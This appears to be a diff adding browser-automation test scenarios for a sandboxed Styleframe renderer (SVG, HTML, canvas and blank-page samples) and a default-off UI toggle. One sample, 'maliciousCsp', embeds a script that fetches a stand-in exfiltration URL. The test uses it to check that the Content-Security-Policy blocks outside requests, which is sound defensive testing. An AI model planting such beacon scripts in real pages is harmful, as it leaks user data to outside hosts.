@@ -925,6 +925,68 @@ def run_all_checks(out_dir: Path | None = None) -> list[tuple[str, bool, str]]:
                 )
                 record("q2-accept-draft-no-cancel-race", ok_stop_race, f"{stop_race_res}")
 
+                # Scenario 17: Q4 static Styleframe isolated render matrix (SVG, HTML/CSS, Canvas 2D,
+                # Hybrid HTML+SVG+inline image, solid/blank rejection, malicious fetch CSP block).
+                sf_matrix_ext_reqs = []
+                def _on_sf_req(req):
+                    url = req.url
+                    if not url.startswith("http://127.0.0.1") and not url.startswith("http://localhost") and not url.startswith("data:") and not url.startswith("blob:") and not url.startswith("about:"):
+                        sf_matrix_ext_reqs.append(url)
+                page.on("request", _on_sf_req)
+                sf_matrix_res = page.evaluate(
+                    """async () => {
+                      const { renderStyleframeInSandbox } = await import('/src/features/motion/motionExporter.ts');
+                      const samples = {
+                        svgSubject: `<!doctype html><html><body style="margin:0;background:#F4F2EB"><svg viewBox="0 0 960 540" width="960" height="540"><rect x="120" y="100" width="380" height="320" rx="18" fill="#182A34"/><circle cx="310" cy="260" r="90" fill="#006B65"/><text x="560" y="220" font-size="36" fill="#182A34">Optical Module</text></svg></body></html>`,
+                        htmlLayout: `<!doctype html><html><body style="margin:0;background:#0F172A;color:#F8FAFC;font-family:sans-serif;display:flex;align-items:center;justify-content:space-between;padding:64px;box-sizing:border-box;width:960px;height:540px"><div style="width:45%;height:260px;background:linear-gradient(135deg,#0EA5E9,#6366F1);border-radius:20px"></div><div style="width:45%"><h1 style="font-size:42px;margin:0">Editorial Grid</h1><p style="font-size:20px;color:#CBD5E1">Structured visual hierarchy</p></div></body></html>`,
+                        canvas2d: `<!doctype html><html><body style="margin:0;background:#111827"><canvas id="c" width="960" height="540"></canvas><script>const ctx=document.getElementById('c').getContext('2d');ctx.fillStyle='#111827';ctx.fillRect(0,0,960,540);ctx.fillStyle='#F59E0B';ctx.fillRect(140,120,300,300);ctx.fillStyle='#10B981';ctx.beginPath();ctx.arc(680,270,120,0,Math.PI*2);ctx.fill();</script></body></html>`,
+                        hybridInline: `<!doctype html><html><body style="margin:0;background:#FAF8F5;position:relative;width:960px;height:540px;font-family:sans-serif"><svg viewBox="0 0 960 540" style="position:absolute;inset:0;width:100%;height:100%"><rect x="80" y="90" width="400" height="360" fill="#1E293B"/></svg><div style="position:absolute;right:80px;top:160px;color:#0F172A"><h2 style="font-size:34px;margin:0">Hybrid SVG+HTML</h2><img width="64" height="64" src="data:image/svg+xml;base64,PHN2ZyB4bWxucz0iaHR0cDovL3d3dy53My5vcmcvMjAwMC9zdmciIHdpZHRoPSI2NCIgaGVpZ2h0PSI2NCI+PHJlY3Qgd2lkdGg9IjY0IiBoZWlnaHQ9IjY0IiBmaWxsPSIjZGY1NTMzIi8+PC9zdmc+" /></div></body></html>`,
+                        solidBlank: `<!doctype html><html><body style="margin:0;width:960px;height:540px;background:#F4F2EB"></body></html>`,
+                        maliciousCsp: `<!doctype html><html><head><meta http-equiv="Content-Security-Policy" content="default-src 'none'; script-src 'self' 'unsafe-inline'; style-src 'self' 'unsafe-inline'; img-src 'self' data: blob:; connect-src 'none'"/></head><body style="margin:0;background:#111"><svg viewBox="0 0 960 540"><rect x="100" y="100" width="400" height="300" fill="#22C55E"/></svg><script>try{fetch('https://example.invalid/q4-exfil').catch(()=>{});}catch(e){}</script></body></html>`,
+                      };
+                      const out = {};
+                      for (const [k, html] of Object.entries(samples)) {
+                        const r = await renderStyleframeInSandbox({ html, width: 640, height: 360 });
+                        out[k] = {
+                          renderStatus: r.renderStatus,
+                          clientIsBlank: r.clientIsBlank,
+                          hasDataUrl: Boolean(r.dataUrl && r.dataUrl.startsWith('data:image/jpeg;base64,')),
+                          dataLen: r.dataUrl ? r.dataUrl.length : 0,
+                        };
+                      }
+                      out.remainingIframes = document.querySelectorAll('iframe').length;
+                      return out;
+                    }"""
+                )
+                page.remove_listener("request", _on_sf_req)
+                ok_sf_matrix = (
+                    sf_matrix_res["svgSubject"]["renderStatus"] == "rendered"
+                    and sf_matrix_res["svgSubject"]["hasDataUrl"]
+                    and sf_matrix_res["htmlLayout"]["renderStatus"] == "rendered"
+                    and sf_matrix_res["canvas2d"]["renderStatus"] == "rendered"
+                    and sf_matrix_res["hybridInline"]["renderStatus"] == "rendered"
+                    and sf_matrix_res["solidBlank"]["renderStatus"] == "blank_rejected"
+                    and sf_matrix_res["solidBlank"]["clientIsBlank"] is True
+                    and sf_matrix_res["maliciousCsp"]["renderStatus"] == "rendered"
+                    and len(sf_matrix_ext_reqs) == 0
+                    and sf_matrix_res["remainingIframes"] == 0
+                )
+                record("q4-styleframe-isolated-render-matrix", ok_sf_matrix, f"ext={sf_matrix_ext_reqs} res={sf_matrix_res}")
+
+                # Scenario 18: Q4 opt-in toggle defaults OFF in Motion Studio UI (preserving Static Compatibility).
+                motion_tab = page.locator('button:has-text("动效"), button:has-text("Motion")').first
+                if motion_tab.count() > 0:
+                    motion_tab.click()
+                    page.wait_for_selector('[data-testid="q4-creative-design-toggle"]', timeout=5000)
+                toggle_checked = page.evaluate(
+                    """() => {
+                      const el = document.querySelector('[data-testid="q4-creative-design-toggle"]');
+                      return el ? el.checked : null;
+                    }"""
+                )
+                ok_q4_ui = toggle_checked is False
+                record("q4-ui-opt-in-default-off", ok_q4_ui, f"toggle_checked={toggle_checked}")
+
                 page.close()
                 browser.close()
         finally:
